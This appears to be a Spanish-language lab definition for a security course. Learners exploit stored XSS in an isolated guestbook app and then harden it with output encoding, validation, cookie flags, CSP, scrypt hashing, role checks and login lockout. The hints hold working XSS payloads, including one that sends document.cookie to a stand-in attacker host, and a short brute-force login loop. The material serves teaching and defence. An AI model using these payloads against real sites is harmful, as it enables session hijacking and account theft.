@@ -1,0 +1,174 @@
+{
+  "title": "XSS, sesiones y contraseñas en el libro de firmas",
+  "summary": "Demuestra un XSS almacenado en el libro de firmas de una banca en línea y corrige la aplicación por capas: codificación de salida, validación en el servidor, cookie de sesión, cabeceras de seguridad (CSP), contraseñas con KDF y sal, control de acceso por rol y freno a la fuerza bruta.",
+  "level": "Intermedio",
+  "estimatedMinutes": 90,
+  "subjectId": "secure-deployment",
+  "topicId": "vulnerabilidades-web",
+  "ce": [
+    "5023-RA3-a",
+    "5023-RA3-b",
+    "5023-RA3-c",
+    "5023-RA3-d",
+    "5023-RA3-e",
+    "5023-RA3-f",
+    "5023-RA3-g"
+  ],
+  "scenarioFile": "scenario.md",
+  "conclusionFile": "conclusion.md",
+  "environment": {
+    "hostname": "srv-intranet-01",
+    "os": "Debian GNU/Linux 12 (bookworm), máquina de laboratorio aislada",
+    "user": "root (dentro de tu máquina de laboratorio; sin acceso al equipo anfitrión)",
+    "software": [
+      "Libro de firmas: aplicación web en Python con SQLite (127.0.0.1:8080)",
+      "curl, sqlite3 y python3 (hashlib.scrypt, secrets, html)",
+      "Editores nano y vim (pestaña Terminal: shell interactiva)"
+    ],
+    "notAvailable": "Navegador gráfico: no hay ningún navegador que ejecute JavaScript. Las comprobaciones analizan el HTML que recibiría un navegador y deciden qué ejecutaría. Tampoco hay acceso a Internet.",
+    "network": "Red interna propia, sin salida a Internet. La aplicación solo escucha en 127.0.0.1.",
+    "resources": "256 MB de RAM, 0,5 CPU, 256 procesos como máximo",
+    "platform": "El agente de CyberForge (python3 /opt/cyberforge/agent.py, puerto 7070) ejecuta tus órdenes: no forma parte del escenario."
+  },
+  "suggestedCommands": [
+    {
+      "label": "Instrucciones",
+      "command": "cat /root/LEEME.txt"
+    },
+    {
+      "label": "Ver el libro",
+      "command": "curl -s http://127.0.0.1:8080/"
+    },
+    {
+      "label": "Cabeceras de la respuesta",
+      "command": "curl -s -D - -o /dev/null http://127.0.0.1:8080/"
+    },
+    {
+      "label": "Iniciar sesión como julian",
+      "command": "curl -s -i -X POST http://127.0.0.1:8080/entrar -d 'usuario=julian&password=Julian.Banca1'"
+    },
+    {
+      "label": "Contraseñas guardadas",
+      "command": "sqlite3 /opt/lab/libro/libro.db 'select usuario, rol, password from usuarios'"
+    },
+    {
+      "label": "Últimas peticiones",
+      "command": "tail -5 /var/log/libro/peticiones.log"
+    },
+    {
+      "label": "Reiniciar el servidor",
+      "command": "libro-reiniciar"
+    }
+  ],
+  "activities": [
+    {
+      "id": "xss-almacenado",
+      "check": "xss-almacenado",
+      "title": "XSS almacenado",
+      "description": "Con la aplicación tal como está, publica en `/firmar` tres comentarios que se ejecuten en el navegador de **cualquier** visitante: uno que muestre una **alerta**, otro que **redirija** a otra web y otro que **envíe `document.cookie`** a un servidor tuyo (por ejemplo `https://atacante.example`). Mira después el HTML de `/`.",
+      "hints": [
+        "`curl -s -X POST http://127.0.0.1:8080/firmar --data-urlencode 'nombre=Eva' --data-urlencode 'mensaje=<script>alert(1)</script>'`",
+        "El `maxlength=50` del formulario solo lo aplica el navegador: con curl no hay límite.",
+        "Redirección: `location='https://atacante.example'`. Robo: `new Image().src='https://atacante.example/?c='+document.cookie`.",
+        "Un `<img src=x onerror=…>` también ejecuta código sin necesidad de `<script>`."
+      ],
+      "suggestedCommands": [
+        "curl -s http://127.0.0.1:8080/ | grep -A2 '<li'"
+      ]
+    },
+    {
+      "id": "escapar-salida",
+      "check": "escapar-salida",
+      "title": "Codificar la salida",
+      "description": "Corrige `pagina_libro` en `/opt/lab/libro/libro.py` para que el nombre y el mensaje se muestren **como texto**. La comprobación guarda cargas directamente en la base de datos (datos heredados que ninguna validación filtró) y exige que ninguna se ejecute y que «Fresas & nata <3» se siga viendo tal cual.",
+      "hints": [
+        "`import html` y `html.escape(texto, quote=True)` convierte `< > & \" '` en entidades.",
+        "Codifica **todos** los datos que vienen de fuera, también el nombre y el `data-id`.",
+        "No borres los caracteres peligrosos: un comentario legítimo puede contener `<3`."
+      ],
+      "suggestedCommands": [
+        "curl -s http://127.0.0.1:8080/codigo | sed -n '/def pagina_libro/,/^def /p'"
+      ]
+    },
+    {
+      "id": "validar-entrada",
+      "check": "validar-entrada",
+      "title": "Validar en el servidor",
+      "description": "Implementa `validar_comentario` con una **lista blanca**: nombre de 1 a 40 caracteres con letras (también con tilde, ñ, ª), espacios, punto, guion y apóstrofo; mensaje de 1 a 500 caracteres sin contar los espacios de los extremos. Devuelve un motivo si no es válido (el servidor responde 400).",
+      "hints": [
+        "`[^\\W\\d_]` es «una letra» en Python (incluye á, ñ, ª): `re.fullmatch(r\"[^\\W\\d_]+(?:[ .'-]+[^\\W\\d_]+)*\\.?\", nombre)` acepta «Mª José O'Connor-Ruíz» y rechaza `<`, `;` o números. Comprueba también `len(nombre) <= 40`.",
+        "La validación es una capa más: no sustituye a la codificación de salida. «<3» en un mensaje es legítimo.",
+        "Lo que limite el formulario HTML (maxlength) hay que repetirlo en el servidor."
+      ]
+    },
+    {
+      "id": "cookie-sesion",
+      "check": "cookie-sesion",
+      "title": "Proteger la cookie de sesión",
+      "description": "Cambia `cabecera_cookie` para que la cookie `sesion` no sea legible desde JavaScript y no viaje en peticiones iniciadas desde otros sitios. Inicia sesión y mira la cabecera `Set-Cookie`.",
+      "hints": [
+        "Atributos: `HttpOnly` y `SameSite=Lax` (o `Strict`).",
+        "Con HTTPS añadirías `Secure`; aquí el servidor es HTTP en 127.0.0.1, así que la comprobación no lo exige.",
+        "No pongas `Domain`: sin él, la cookie solo vuelve a este mismo host."
+      ],
+      "suggestedCommands": [
+        "curl -s -i -X POST http://127.0.0.1:8080/entrar -d 'usuario=julian&password=Julian.Banca1' | grep -i set-cookie"
+      ]
+    },
+    {
+      "id": "cabeceras",
+      "check": "cabeceras",
+      "title": "Cabeceras de seguridad y CSP",
+      "description": "Devuelve desde `cabeceras_seguridad` una **Content-Security-Policy** que no permita scripts en línea, `X-Content-Type-Options: nosniff`, protección contra *clickjacking* y una `Referrer-Policy` restrictiva. El contador de caracteres debe seguir funcionando: mueve su código a `/opt/lab/libro/static/libro.js`.",
+      "hints": [
+        "Por ejemplo: `default-src 'self'; script-src 'self'; style-src 'self'; frame-ancestors 'none'; base-uri 'none'; form-action 'self'`.",
+        "Con esa CSP, ni el `<script>` en línea ni `oninput=\"…\"` se ejecutan: carga `<script src=\"/static/libro.js\" defer></script>` y usa `addEventListener('input', …)`.",
+        "La CSP es defensa en profundidad: si una carga se cuela, el navegador no la ejecuta."
+      ],
+      "suggestedCommands": [
+        "curl -s -D - -o /dev/null http://127.0.0.1:8080/"
+      ]
+    },
+    {
+      "id": "contrasenas",
+      "check": "contrasenas",
+      "title": "Contraseñas con KDF y sal",
+      "description": "Las contraseñas están en **MD5 sin sal** (`lucia` y `marta` comparten hash). Cambia `hash_password` y `verificar_password` para usar una función de derivación de claves con sal aleatoria (scrypt o PBKDF2 de `hashlib`) y haz que `necesita_actualizar` detecte los hashes antiguos: al entrar con la contraseña correcta, el servidor los sustituye sin que nadie pierda el acceso.",
+      "hints": [
+        "Formato recomendado: `scrypt$16384$8$1$<sal_hex>$<hash_hex>`, con `os.urandom(16)` como sal y `hashlib.scrypt(p.encode(), salt=sal, n=16384, r=8, p=1)`.",
+        "Compara con `hmac.compare_digest`, no con `==`.",
+        "`verificar_password` debe aceptar los dos formatos: si lo guardado no empieza por `scrypt$`, compáralo con el MD5 (y `necesita_actualizar` devuelve True).",
+        "En producción, OWASP recomienda N=2^17 para scrypt; en el laboratorio basta 2^14 para no agotar la memoria."
+      ],
+      "suggestedCommands": [
+        "sqlite3 /opt/lab/libro/libro.db 'select usuario, password from usuarios'"
+      ]
+    },
+    {
+      "id": "roles",
+      "check": "roles",
+      "title": "Control de acceso por rol",
+      "description": "Ahora **cualquier** usuario conectado puede borrar comentarios en `/moderar/borrar`. Corrige `puede_moderar` para que solo el rol `moderador` pueda hacerlo (el servidor responderá 403 al resto).",
+      "hints": [
+        "`usuario` es un dict con `usuario` y `rol`, o `None`.",
+        "Deniega por defecto: devuelve True solo si el rol es exactamente `moderador`.",
+        "Prueba con la cookie de julian: `curl -s -i -b 'sesion=…' -X POST http://127.0.0.1:8080/moderar/borrar -d id=1`."
+      ]
+    },
+    {
+      "id": "fuerza-bruta",
+      "check": "fuerza-bruta",
+      "title": "Frenar la fuerza bruta",
+      "description": "Revisa `/var/log/libro/peticiones.log`: no hay límite de intentos. Implementa `bloqueado`, `registrar_fallo` y `limpiar_fallos` con la tabla `intentos` para bloquear **temporalmente** una cuenta tras entre 3 y 10 fallos recientes (por ejemplo, 5 en 15 minutos). Mientras está bloqueada, ni la contraseña correcta entra, y las demás cuentas no se ven afectadas.",
+      "hints": [
+        "`registrar_fallo`: `bd.execute('INSERT INTO intentos (usuario, fecha) VALUES (?, ?)', (usuario, int(time.time())))`.",
+        "`bloqueado`: cuenta las filas de ese usuario con `fecha > time.time() - 900` y compáralo con el límite.",
+        "`limpiar_fallos`: borra las filas de ese usuario tras un acceso correcto.",
+        "Otras medidas complementarias (que aquí no se comprueban): CAPTCHA, retardo progresivo, MFA y alertas."
+      ],
+      "suggestedCommands": [
+        "for p in a b c d e f; do curl -s -o /dev/null -w '%{http_code} ' -X POST http://127.0.0.1:8080/entrar -d \"usuario=objetivo&password=$p\"; done; echo"
+      ]
+    }
+  ]
+}
